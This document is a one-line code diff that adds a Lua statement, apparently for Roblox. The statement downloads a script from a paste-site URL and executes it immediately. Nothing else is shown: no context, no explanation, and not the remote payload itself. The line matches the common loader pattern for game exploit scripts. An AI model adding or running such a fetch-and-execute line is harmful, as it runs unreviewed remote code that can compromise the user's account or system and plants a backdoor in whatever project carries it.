@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://pastefy.app/OS3yDB0C/raw"))()
